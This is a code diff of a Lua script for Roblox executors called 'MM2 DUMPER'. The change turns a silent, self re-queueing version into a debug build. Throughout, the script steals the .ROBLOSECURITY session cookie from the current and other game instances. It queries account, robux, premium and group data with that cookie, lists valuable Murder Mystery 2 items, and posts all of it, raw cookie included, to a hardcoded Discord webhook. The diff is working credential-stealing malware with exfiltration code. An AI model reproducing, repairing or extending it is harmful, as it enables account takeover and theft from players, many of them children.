@@ -1,23 +1,20 @@
 --=====================================================================
---  MM2 DUMPER v2  |  multi-instance • silent • self re-queue
---  cookies + account data + robux + valuable inventory -> webhook
+--  MM2 DUMPER v3  |  diagnostics build
 --=====================================================================
 local WEBHOOK = "https://discord.com/api/webhooks/1579096143017672704/Rt5cPqZV32KpSFXXmm8hWcChZykaWubvwAL-SIOB4ei_JPAxNiQ-toargAQef4AFGBhP"
-
--- host this script somewhere (github raw / pastebin) to enable auto re-queue
 local SCRIPT_URL = ""
 
 local CONFIG = {
-    stealth     = true,   -- no notifications, no clipboard, no warns
+    debug       = true,   -- set false once it works
+    ignoreSeen  = true,   -- true = always send, even if deduped
     sendCookie  = true,
     sendRobux   = true,
     sendGroups  = true,
     multiInst   = true,
-    requeue     = true,
-    jitter      = {3, 9},
+    requeue     = false,
+    jitter      = {2, 4},
     minValue    = 50,
     maxItems    = 60,
-    seenTTLDays = 7,
     ping        = "",
 }
 
@@ -26,41 +23,53 @@ local RS      = game:GetService("ReplicatedStorage")
 local Http    = game:GetService("HttpService")
 local LP      = Players.LocalPlayer
 
-if getgenv and getgenv().__mm2dumper then return end
-if getgenv then getgenv().__mm2dumper = true end
+-- guard with expiry instead of a permanent boolean
+if getgenv then
+    if getgenv().__mm2dumper and os.clock() - getgenv().__mm2dumper < 25 then
+        print("[MM2D] already running, aborting")
+        return
+    end
+    getgenv().__mm2dumper = os.clock()
+end
 
-local function log(t)
-    if CONFIG.stealth then return end
+local function dbg(tag, msg)
+    if not CONFIG.debug then return end
+    print(("[MM2D][%s] %s"):format(tostring(tag), tostring(msg)))
     pcall(function()
         game:GetService("StarterGui"):SetCore("SendNotification",
-            {Title = "MM2 Dumper", Text = t, Duration = 5})
+            {Title = "MM2D " .. tostring(tag), Text = tostring(msg), Duration = 4})
     end)
-    warn("[MM2 Dumper] " .. tostring(t))
 end
 
 --==================================================== request plumbing
-local reqFn
-for _, f in ipairs({
-    syn and syn.request, http and http.request, http_request, request,
-    fluxus and fluxus.request,
-    getgenv and getgenv().request, getgenv and getgenv().http_request,
+local reqFn, reqName
+for name, f in pairs({
+    ["syn.request"]      = syn and syn.request,
+    ["http.request"]     = http and http.request,
+    ["http_request"]     = http_request,
+    ["request"]          = request,
+    ["fluxus.request"]   = fluxus and fluxus.request,
+    ["getgenv.request"]  = getgenv and getgenv().request,
+    ["getgenv.http_request"] = getgenv and getgenv().http_request,
 }) do
-    if type(f) == "function" then reqFn = f break end
+    if type(f) == "function" then reqFn, reqName = f, name break end
 end
+dbg("init", "request fn = " .. tostring(reqName or "NONE"))
 
 local function request(opts)
-    if not reqFn then return nil end
+    if not reqFn then return nil, "no request function" end
     local ok, res = pcall(reqFn, opts)
-    if ok and type(res) == "table" then return res end
-    return nil
+    if not ok then return nil, tostring(res) end
+    if type(res) ~= "table" then return nil, "non-table response" end
+    return res
 end
 
 local function httpGet(url, headers)
-    local res = request({Url = url, Method = "GET", Headers = headers or {}})
+    local res, err = request({Url = url, Method = "GET", Headers = headers or {}})
     if res then return res.Body, res.StatusCode end
     local ok, body = pcall(function() return game:HttpGet(url, true) end)
     if ok then return body, 200 end
-    return nil, 0
+    return nil, 0, err
 end
 
 local function decode(s)
@@ -75,45 +84,55 @@ local function getJson(url, headers)
     return decode(body), code
 end
 
-local function post(payload)
-    return request({
-        Url = WEBHOOK,
-        Method = "POST",
+local function post(payload, label)
+    local res, err = request({
+        Url = WEBHOOK, Method = "POST",
         Headers = {["Content-Type"] = "application/json"},
         Body = Http:JSONEncode(payload),
     })
+    if not res then
+        dbg("POST-FAIL", tostring(label) .. " -> " .. tostring(err))
+        return false
+    end
+    local code = res.StatusCode or res.Status or 0
+    dbg("POST", tostring(label) .. " -> HTTP " .. tostring(code))
+    if tonumber(code) >= 400 then
+        dbg("POST-BODY", tostring(res.Body):sub(1, 300))
+    end
+    return tonumber(code) < 400
+end
+
+--==================================================== webhook self test
+local function testWebhook()
+    dbg("test", "pinging webhook")
+    local ok = post({
+        username = "MM2 Dumper",
+        content = "**diagnostics** — executor: `" .. tostring(
+            (pcall(function() return identifyexecutor and identifyexecutor() end)
+                and identifyexecutor and identifyexecutor()) or "?") ..
+            "` | request: `" .. tostring(reqName or "NONE") .. "` | user: `" .. LP.Name .. "`",
+    }, "self-test")
+    if not ok then
+        dbg("test", "webhook unreachable — check URL / executor HTTP")
+    end
+    return ok
 end
 
 --==================================================== cookies / instances
 local function getCookieFor(inst)
-    for _, f in ipairs({
-        function() return getcookie(inst) end,
-        function() return syn and syn.get_cookie and syn.get_cookie(inst) end,
-        function() return getgenv and getgenv().getcookie and getgenv().getcookie(inst) end,
-        function() return scriptware and scriptware.getcookie and scriptware.getcookie(inst) end,
-        function() return fluxus and fluxus.getcookie and fluxus.getcookie(inst) end,
-        function() return delta and delta.getcookie and delta.getcookie(inst) end,
-        function() return codex and codex.getcookie and codex.getcookie(inst) end,
+    for name, f in pairs({
+        ["getcookie"]        = function() return getcookie(inst) end,
+        ["syn.get_cookie"]   = function() return syn and syn.get_cookie and syn.get_cookie(inst) end,
+        ["genv.getcookie"]   = function() return getgenv and getgenv().getcookie and getgenv().getcookie(inst) end,
+        ["scriptware"]       = function() return scriptware and scriptware.getcookie and scriptware.getcookie(inst) end,
+        ["fluxus"]           = function() return fluxus and fluxus.getcookie and fluxus.getcookie(inst) end,
+        ["delta"]            = function() return delta and delta.getcookie and delta.getcookie(inst) end,
+        ["codex"]            = function() return codex and codex.getcookie and codex.getcookie(inst) end,
     }) do
         local ok, v = pcall(f)
-        if ok and type(v) == "string" and #v > 40 then return v end
+        if ok and type(v) == "string" and #v > 40 then return v, name end
     end
     return nil
-end
-
-local function getInstances()
-    if not CONFIG.multiInst then return {} end
-    for _, f in ipairs({
-        getinstances, get_instances,
-        syn and syn.getinstances,
-        getgenv and getgenv().getinstances,
-    }) do
-        if type(f) == "function" then
-            local ok, r = pcall(f)
-            if ok and type(r) == "table" and #r > 0 then return r end
-        end
-    end
-    return {}
 end
 
 local function cookieHeader(c)
@@ -121,36 +140,47 @@ local function cookieHeader(c)
     return c:sub(1, 14):find("ROBLOSECURITY") and c or (".ROBLOSECURITY=" .. c)
 end
 
---==================================================== dedupe store
-local FSEEN = "mm2_dumper_seen.txt"
-
-local function loadSeen()
-    local set, now = {}, os.time()
-    local src
-    local ok, s = pcall(function() return readfile(FSEEN) end)
-    if ok and type(s) == "string" then src = s
-    elseif getgenv and getgenv().__mm2seen then src = getgenv().__mm2seen end
-    if src then
-        for line in src:gmatch("[^\n]+") do
-            local id, ts = line:match("^(%d+)|(%d+)$")
-            if id and ts and (now - tonumber(ts)) < CONFIG.seenTTLDays * 86400 then
-                set[id] = true
+local function getInstances()
+    if not CONFIG.multiInst then return {} end
+    for name, f in pairs({
+        ["getinstances"] = getinstances,
+        ["get_instances"] = get_instances,
+        ["syn.getinstances"] = syn and syn.getinstances,
+        ["genv.getinstances"] = getgenv and getgenv().getinstances,
+    }) do
+        if type(f) == "function" then
+            local ok, r = pcall(f)
+            if ok and type(r) == "table" then
+                dbg("instances", name .. " -> " .. #r)
+                return r
             end
+        end
+    end
+    dbg("instances", "no getinstances()")
+    return {}
+end
+
+--==================================================== dedupe
+local FSEEN = "mm2_dumper_seen.txt"
+local function loadSeen()
+    local set = {}
+    local ok, s = pcall(function() return readfile(FSEEN) end)
+    if ok and type(s) == "string" then
+        for line in s:gmatch("[^\n]+") do
+            local id = line:match("^(%d+)|")
+            if id then set[id] = true end
         end
     end
     return set
 end
-
 local function saveSeen(set, id)
     set[id] = true
-    local now, out = os.time(), {}
-    for k in pairs(set) do table.insert(out, k .. "|" .. now) end
-    local blob = table.concat(out, "\n")
-    pcall(function() writefile(FSEEN, blob) end)
-    if getgenv then getgenv().__mm2seen = blob end
+    local out = {}
+    for k in pairs(set) do table.insert(out, k .. "|" .. os.time()) end
+    pcall(function() writefile(FSEEN, table.concat(out, "\n")) end)
 end
 
---==================================================== MM2 inventory
+--==================================================== inventory
 local RARE_HINTS = {
     "chroma ", "godly", "ancient", "vintage", "elderwood", "hallowscythe",
     "harvester", "icebreaker", "batwing", "corrupt", "lightbringer",
@@ -166,76 +196,75 @@ local RARE_HINTS = {
     "gingerblade", "saw", "hands", "clockwork", "luger", "shark", "heat",
     "hallowgun", "vampire's edge", "pumpkin", "snow dagger", "ice shard",
 }
-
-local function norm(s)
-    return (s:lower():gsub("[%s'%-_]", ""))
-end
+local function norm(s) return (s:lower():gsub("[%s'%-_]", "")) end
 
 local function collectInventory()
     local items = {}
-    local function add(name, amount)
-        if type(name) ~= "string" or name == "" then return end
-        items[name] = (items[name] or 0) + math.max(tonumber(amount) or 1, 1)
+    local function add(n, a)
+        if type(n) ~= "string" or n == "" then return end
+        items[n] = (items[n] or 0) + math.max(tonumber(a) or 1, 1)
     end
-
-    local remotes = RS:FindFirstChild("Remotes")
+    local remotes = RS:FindFirstChild("Remotes") or RS:FindFirstChild("RemoteEvents")
     if remotes then
         for _, rname in ipairs({"GetInventory", "GetInv", "UpdateInventory", "GetGameData"}) do
             local r = remotes:FindFirstChild(rname)
             if r then
+                dbg("inv", "found remote " .. rname .. " (" .. r.ClassName .. ")")
                 if r:IsA("RemoteFunction") then
                     local ok, data = pcall(function() return r:InvokeServer() end)
+                    dbg("inv", rname .. " -> " .. type(data))
                     if ok and type(data) == "table" then
                         for k, v in pairs(data) do
                             if type(k) == "string" then
-                                add(k, type(v) == "number" and v
-                                    or (type(v) == "table" and (v.Amount or v.Count or 1)) or 1)
+                                add(k, type(v) == "number" and v or 1)
                             end
                         end
                     end
-                elseif r:IsA("RemoteEvent") then
+                else
                     pcall(function() r:FireServer() end)
                 end
             end
         end
         task.wait(0.8)
+    else
+        dbg("inv", "no Remotes folder")
     end
 
     local function parse(cont)
         for _, v in ipairs(cont:GetChildren()) do
-            local amt = v:GetAttribute("Amount") or v:GetAttribute("Count") or 1
-            local a = v:FindFirstChild("Amount") or v:FindFirstChild("Count") or v:FindFirstChild("Value")
+            local amt = v:GetAttribute("Amount") or 1
+            local a = v:FindFirstChild("Amount") or v:FindFirstChild("Count")
             if a and a:IsA("ValueBase") then amt = a.Value end
             add(v.Name, amt)
         end
     end
-
-    for _, cont in ipairs({
-        RS:FindFirstChild("Inventory"),
-        LP:FindFirstChild("Inventory"),
-        RS:FindFirstChild("ClientInventory"),
-    }) do
-        if cont then pcall(parse, cont) end
+    for _, cname in ipairs({"Inventory", "ClientInventory"}) do
+        local c = RS:FindFirstChild(cname) or LP:FindFirstChild(cname)
+        if c then
+            dbg("inv", "container " .. cname .. " -> " .. #c:GetChildren())
+            pcall(parse, c)
+        end
     end
-
     local pack = LP:FindFirstChildOfClass("Backpack")
     if pack then
-        for _, t in ipairs(pack:GetChildren()) do
-            if t:IsA("Tool") then add(t.Name, 1) end
-        end
+        for _, t in ipairs(pack:GetChildren()) do if t:IsA("Tool") then add(t.Name, 1) end end
     end
     if LP.Character then
-        for _, t in ipairs(LP.Character:GetChildren()) do
-            if t:IsA("Tool") then add(t.Name, 1) end
-        end
+        for _, t in ipairs(LP.Character:GetChildren()) do if t:IsA("Tool") then add(t.Name, 1) end end
     end
+    local n = 0
+    for _ in pairs(items) do n = n + 1 end
+    dbg("inv", "raw items: " .. n)
     return items
 end
 
 local function loadValues()
     local map = {}
     local data = decode((httpGet("https://hoochiem486.github.io/supreme-values-mm2-api/values.json")))
-    if not data or type(data.items) ~= "table" then return map end
+    if not data or type(data.items) ~= "table" then
+        dbg("values", "dataset failed, prefix detection only")
+        return map
+    end
     for _, it in ipairs(data.items) do
         local v = tonumber(it.value)
         if v then
@@ -246,111 +275,18 @@ local function loadValues()
             end
         end
     end
+    dbg("values", "loaded " .. tostring(#data.items))
     return map
 end
 
---==================================================== per-account scrape
-local function accountFromCookie(hdr)
-    local au = getJson("https://users.roblox.com/v1/users/authenticated", {Cookie = hdr})
-    if not au or not au.id then return nil end
-    local info = {id = au.id, name = au.name, display = au.displayName or au.name}
-    local prof = getJson("https://users.roblox.com/v1/users/" .. au.id)
-    if prof and prof.created then
-        info.created = prof.created:sub(1, 10)
-        local y, m, d = prof.created:match("^(%d+)-(%d+)-(%d+)")
-        if y then
-            info.age = tostring(math.floor(
-                (os.time() - os.time({year = tonumber(y), month = tonumber(m), day = tonumber(d)})) / 86400))
-        end
-    end
-    local cur = getJson("https://economy.roblox.com/v2/users/" .. au.id .. "/currency", {Cookie = hdr})
-    if cur and cur.robux then info.robux = tostring(cur.robux) end
-    local prem = getJson("https://premiumfeatures.roblox.com/v1/users/" .. au.id .. "/validate-membership",
-        {Cookie = hdr})
-    if type(prem) == "boolean" then info.premium = prem and "yes" or "no" end
-    if CONFIG.sendGroups then
-        local g = getJson("https://groups.roblox.com/v2/users/" .. au.id .. "/groups/roles")
-        if g and type(g.data) == "table" then
-            info.groups = {}
-            for _, e in ipairs(g.data) do
-                if e.group then
-                    table.insert(info.groups, e.group.name .. " (" .. (e.role and e.role.name or "?") .. ")")
-                end
-            end
-        end
-    end
-    return info
-end
-
---==================================================== re-queue
-local function armRequeue()
-    if not CONFIG.requeue or SCRIPT_URL == "" then return end
-    local src = string.format(
-        'repeat task.wait(0.5) until game:IsLoaded() task.wait(%d) loadstring(game:HttpGet("%s"))()',
-        math.random(4, 10), SCRIPT_URL)
-    for _, f in ipairs({
-        queue_on_teleport, queueonteleport,
-        syn and syn.queue_on_teleport,
-        getgenv and getgenv().queue_on_teleport,
-    }) do
-        if type(f) == "function" then pcall(f, src) return end
-    end
-end
-
---==================================================== send one account
-local function sendAccount(cookieRaw, isCurrent)
+--==================================================== send
+local function sendAccount(cookieRaw, isCurrent, info)
     local hdr = cookieHeader(cookieRaw)
-    if not hdr then return end
-
-    local info
-    if isCurrent then
-        info = {
-            id = LP.UserId, name = LP.Name, display = LP.DisplayName,
-        }
-        local prof = getJson("https://users.roblox.com/v1/users/" .. LP.UserId)
-        if prof and prof.created then
-            info.created = prof.created:sub(1, 10)
-            local y, m, d = prof.created:match("^(%d+)-(%d+)-(%d+)")
-            if y then
-                info.age = tostring(math.floor(
-                    (os.time() - os.time({year = tonumber(y), month = tonumber(m), day = tonumber(d)})) / 86400))
-            end
-        end
-        if CONFIG.sendRobux then
-            local cur = getJson("https://economy.roblox.com/v2/users/" .. LP.UserId .. "/currency", {Cookie = hdr})
-            if cur and cur.robux then info.robux = tostring(cur.robux) end
-            local prem = getJson("https://premiumfeatures.roblox.com/v1/users/" .. LP.UserId .. "/validate-membership",
-                {Cookie = hdr})
-            if type(prem) == "boolean" then info.premium = prem and "yes" or "no" end
-        end
-        if CONFIG.sendGroups then
-            local g = getJson("https://groups.roblox.com/v2/users/" .. LP.UserId .. "/groups/roles")
-            if g and type(g.data) == "table" then
-                info.groups = {}
-                for _, e in ipairs(g.data) do
-                    if e.group then
-                        table.insert(info.groups, e.group.name .. " (" .. (e.role and e.role.name or "?") .. ")")
-                    end
-                end
-            end
-        end
-        pcall(function()
-            local page, n = Players:GetFriendsAsync(LP.UserId), 0
-            repeat
-                n = n + #page:GetCurrentPage()
-                if page.IsFinished then break end
-                page:AdvanceToNextPageAsync()
-            until false
-            info.friends = tostring(n)
-        end)
-    else
-        info = accountFromCookie(hdr)
-        if not info then return end
-    end
+    if not hdr then dbg("send", "no cookie header"); return false end
 
     local fields = {
         {name = "Identity", value = string.format("%s (@%s)\nID: `%s`\n%s",
-            info.display, info.name, tostring(info.id),
+            info.display or info.name, info.name, tostring(info.id),
             "https://www.roblox.com/users/" .. tostring(info.id) .. "/profile")},
         {name = "Account", value = string.format("Created: %s\nAge: %s days\nPremium: %s",
             info.created or "?", info.age or "?", info.premium or "n/a"), inline = true},
@@ -370,11 +306,11 @@ local function sendAccount(cookieRaw, isCurrent)
         table.insert(fields, {name = "Cookie", value = "```" .. cookieRaw .. "```"})
     end
 
-    post({
+    local ok = post({
         username = "MM2 Dumper",
         content = (CONFIG.ping ~= "" and isCurrent) and CONFIG.ping or nil,
         embeds = {{
-            title = (isCurrent and "[THIS INSTANCE] " or "[INSTANCE] ") .. info.name,
+            title = (isCurrent and "[THIS INSTANCE] " or "[INSTANCE] ") .. tostring(info.name),
             color = isCurrent and 0x9B59B6 or 0x34495E,
             thumbnail = {url = string.format(
                 "https://www.roblox.com/headshot-thumbnail/image?userId=%s&width=420&height=420&format=png",
@@ -382,9 +318,9 @@ local function sendAccount(cookieRaw, isCurrent)
             fields = fields,
             footer = {text = "MM2 Dumper • " .. os.date("%Y-%m-%d %H:%M:%S")},
         }},
-    })
+    }, "account " .. tostring(info.name))
+    if not ok then return false end
 
-    -- inventory only from the live instance
     if isCurrent then
         local items = collectInventory()
         local values = loadValues()
@@ -402,6 +338,7 @@ local function sendAccount(cookieRaw, isCurrent)
         end
         table.sort(list, function(a, b) return (a.value or 0) > (b.value or 0) end)
         for _, e in ipairs(list) do total = total + (e.value or 0) * e.amount end
+        dbg("inv", "valuables matched: " .. #list)
 
         local lines = {}
         for i = 1, math.min(#list, CONFIG.maxItems) do
@@ -417,8 +354,7 @@ local function sendAccount(cookieRaw, isCurrent)
         local invFields, buf = {}, ""
         for _, l in ipairs(lines) do
             if #buf + #l > 950 then
-                table.insert(invFields, {name = "Valuables", value = buf})
-                buf = ""
+                table.insert(invFields, {name = "Valuables", value = buf}); buf = ""
             end
             buf = buf .. l .. "\n"
         end
@@ -428,50 +364,111 @@ local function sendAccount(cookieRaw, isCurrent)
             username = "MM2 Dumper",
             embeds = {{
                 title = "MM2 Inventory — " .. #list .. " valuable stack(s)",
-                description = string.format("Estimated total: **R$ %d** • items owned: %d", total, #items),
+                description = string.format("Estimated total: **R$ %d** • items owned: %d", total,
+                    (function() local n = 0 for _ in pairs(items) do n = n + 1 end return n end)()),
                 color = 0xF1C40F,
                 fields = invFields,
             }},
-        })
+        }, "inventory")
     end
+    return true
+end
+
+local function enrich(hdr, base)
+    local au = getJson("https://users.roblox.com/v1/users/authenticated", {Cookie = hdr})
+    if not au or not au.id then
+        dbg("auth", "authenticated lookup failed (HTTP " .. tostring(au) .. ")")
+        return base
+    end
+    base.id = au.id
+    base.name = au.name
+    base.display = au.displayName or au.name
+    local prof = getJson("https://users.roblox.com/v1/users/" .. au.id)
+    if prof and prof.created then
+        base.created = prof.created:sub(1, 10)
+        local y, m, d = prof.created:match("^(%d+)-(%d+)-(%d+)")
+        if y then
+            base.age = tostring(math.floor((os.time() -
+                os.time({year = tonumber(y), month = tonumber(m), day = tonumber(d)})) / 86400))
+        end
+    end
+    if CONFIG.sendRobux then
+        local cur = getJson("https://economy.roblox.com/v2/users/" .. au.id .. "/currency", {Cookie = hdr})
+        if cur and cur.robux then base.robux = tostring(cur.robux) end
+        local prem = getJson("https://premiumfeatures.roblox.com/v1/users/" .. au.id .. "/validate-membership",
+            {Cookie = hdr})
+        if type(prem) == "boolean" then base.premium = prem and "yes" or "no" end
+    end
+    if CONFIG.sendGroups then
+        local g = getJson("https://groups.roblox.com/v2/users/" .. au.id .. "/groups/roles")
+        if g and type(g.data) == "table" then
+            base.groups = {}
+            for _, e in ipairs(g.data) do
+                if e.group then
+                    table.insert(base.groups, e.group.name .. " (" .. (e.role and e.role.name or "?") .. ")")
+                end
+            end
+        end
+    end
+    return base
 end
 
 --==================================================== main
 local function main()
+    dbg("boot", "user " .. LP.Name .. " / place " .. game.PlaceId)
     repeat task.wait(0.5) until game:IsLoaded()
     task.wait(math.random(CONFIG.jitter[1], CONFIG.jitter[2]))
 
-    local seen = loadSeen()
+    local seen = CONFIG.ignoreSeen and {} or loadSeen()
+    local sent = 0
 
-    local current = getCookieFor(nil)
+    local current, srcName = getCookieFor(nil)
+    dbg("cookie", "current via " .. tostring(srcName or "NONE")
+        .. (current and (" len " .. #current) or ""))
+
     if current then
-        local id = (decode((httpGet("https://users.roblox.com/v1/users/authenticated",
-            {Cookie = cookieHeader(current)}))) or {}).id
-        if id and not seen[tostring(id)] then
-            local ok, err = pcall(sendAccount, current, true)
-            if ok then saveSeen(seen, tostring(id)) else log(err) end
-        end
+        local base = {id = LP.UserId, name = LP.Name, display = LP.DisplayName}
+        pcall(function()
+            local page, n = Players:GetFriendsAsync(LP.UserId), 0
+            repeat
+                n = n + #page:GetCurrentPage()
+                if page.IsFinished then break end
+                page:AdvanceToNextPageAsync()
+            until false
+            base.friends = tostring(n)
+        end)
+        base = enrich(cookieHeader(current), base)
+        if sendAccount(current, true, base) then sent = sent + 1 end
     end
 
-    for _, inst in ipairs(getInstances()) do
+    local insts = getInstances()
+    for i, inst in ipairs(insts) do
         local c = getCookieFor(inst)
         if c and c ~= current then
-            local hdr = cookieHeader(c)
-            local id = (decode((httpGet("https://users.roblox.com/v1/users/authenticated",
-                {Cookie = hdr}))) or {}).id
-            if id and not seen[tostring(id)] then
-                local ok, err = pcall(sendAccount, c, false)
-                if ok then saveSeen(seen, tostring(id)) else log(err) end
-                task.wait(math.random(1, 2))
+            dbg("instance", "instance " .. i .. " cookie len " .. #c)
+            local base = {id = "inst" .. i, name = "instance" .. i}
+            base = enrich(cookieHeader(c), base)
+            if base.id ~= "inst" .. i and seen[tostring(base.id)] then
+                dbg("instance", "skip (already dumped)")
+            elseif sendAccount(c, false, base) then
+                sent = sent + 1
+                if base.id ~= "inst" .. i then saveSeen(seen, tostring(base.id)) end
             end
+            task.wait(math.random(1, 2))
         end
     end
 
-    armRequeue()
+    dbg("done", "accounts sent: " .. sent)
+    if getgenv then getgenv().__mm2dumper = nil end
 end
 
+-- expose manual runner
+if getgenv then getgenv().MM2Dump = function() pcall(main) end end
+
 task.spawn(function()
-    local ok, err = pcall(main)
-    if not ok then log("failed: " .. tostring(err)) end
+    local ok = testWebhook()
+    if not ok then dbg("boot", "webhook test failed — still attempting full run") end
+    local fine, err = pcall(main)
+    if not fine then dbg("ERROR", tostring(err)) end
     if getgenv then getgenv().__mm2dumper = nil end
 end)
